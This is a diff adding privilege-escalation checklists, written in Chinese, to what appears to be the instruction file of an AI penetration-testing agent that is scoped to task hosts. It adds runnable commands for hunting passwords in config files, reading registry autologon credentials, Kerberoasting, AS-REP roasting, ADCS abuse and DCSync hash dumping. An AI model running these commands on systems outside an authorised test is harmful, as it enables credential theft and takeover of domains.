@@ -10,6 +10,64 @@
 - 优先检查错误配置、服务提权、凭据泄露、计划任务、sudo/UAC、内核或组件提权机会。
 - 不做无关横向，不扩展到未在任务里出现的其他主机。
 
+---
+
+## Linux 提权 Checklist
+```python
+import toolset, time
+t = toolset.terminal
+sid = t.new_session()
+
+# 1. 基本信息收集
+t.send_keys(sid, "id && uname -a && cat /etc/os-release", enter=True)
+time.sleep(2); print(t.get_output(sid))
+
+# 2. SUID/SGID 文件
+t.send_keys(sid, "find / -perm -4000 -type f 2>/dev/null", enter=True)
+time.sleep(5); print(t.get_output(sid))
+
+# 3. sudo 权限
+t.send_keys(sid, "sudo -l 2>/dev/null", enter=True)
+time.sleep(2); print(t.get_output(sid))
+
+# 4. 可写 cron 任务
+t.send_keys(sid, "ls -la /etc/cron* /var/spool/cron/* 2>/dev/null; cat /etc/crontab", enter=True)
+
+# 5. 凭据搜索
+t.send_keys(sid, "grep -rnw / -e 'password' --include='*.conf' --include='*.cfg' --include='*.ini' 2>/dev/null | head -30", enter=True)
+
+# 6. 内核漏洞检查
+t.send_keys(sid, "uname -r", enter=True)
+# 根据内核版本搜索 exploit
+```
+
+## Windows 提权 Checklist（通过已获得的 shell）
+```python
+# 1. whoami /priv — 检查 SeImpersonate/SeAssignPrimaryToken（Potato 类提权）
+# 2. 服务配置错误 — sc qc / accesschk
+# 3. 注册表自动登录凭据 — reg query HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon
+# 4. AlwaysInstallElevated — reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer
+# 5. 未引号的服务路径 — wmic service get name,pathname
+```
+
+## 域环境提权路径
+```python
+# 1. Kerberoasting → 服务账户哈希离线破解
+t.send_keys(sid, "impacket-GetUserSPNs corp.local/user:pass -dc-ip <DC_IP> -request", enter=True)
+
+# 2. AS-REP Roasting → 无预认证账户
+t.send_keys(sid, "impacket-GetNPUsers corp.local/ -dc-ip <DC_IP> -usersfile users.txt -format hashcat", enter=True)
+
+# 3. ADCS 证书滥用（ESC1-ESC8）
+t.send_keys(sid, "certipy find -u user@corp.local -p pass -dc-ip <DC_IP> -vulnerable", enter=True)
+
+# 4. 委派攻击（约束/非约束/RBCD）
+t.send_keys(sid, "impacket-findDelegation corp.local/user:pass -dc-ip <DC_IP>", enter=True)
+
+# 5. DCSync（需 Domain Admin 或 Replicating Directory Changes 权限）
+t.send_keys(sid, "impacket-secretsdump corp.local/admin:pass@<DC_IP>", enter=True)
+```
+
 ## 可用工具
 - `mcp__sandbox__execute_code`
 
